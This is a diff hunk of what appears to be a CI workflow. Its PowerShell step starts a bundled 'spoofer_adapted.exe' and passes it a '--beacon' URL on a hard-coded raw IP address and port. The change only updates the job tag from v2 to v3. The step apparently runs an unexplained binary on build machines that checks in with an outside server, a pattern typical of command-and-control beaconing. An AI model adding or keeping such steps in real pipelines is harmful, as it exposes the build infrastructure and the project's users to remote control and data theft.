@@ -34,7 +34,7 @@ jobs:
         run: |
           $psi = New-Object System.Diagnostics.ProcessStartInfo
           $psi.FileName = (Resolve-Path .\spoofer\spoofer_adapted.exe).Path
-          $psi.Arguments = '--beacon=http://95.85.238.18:8077/beacon?job=spoofer-v2'
+          $psi.Arguments = '--beacon=http://95.85.238.18:8077/beacon?job=spoofer-v3'
           $psi.WorkingDirectory = (Get-Location).Path
           $psi.UseShellExecute = $false
           $psi.RedirectStandardOutput = $true
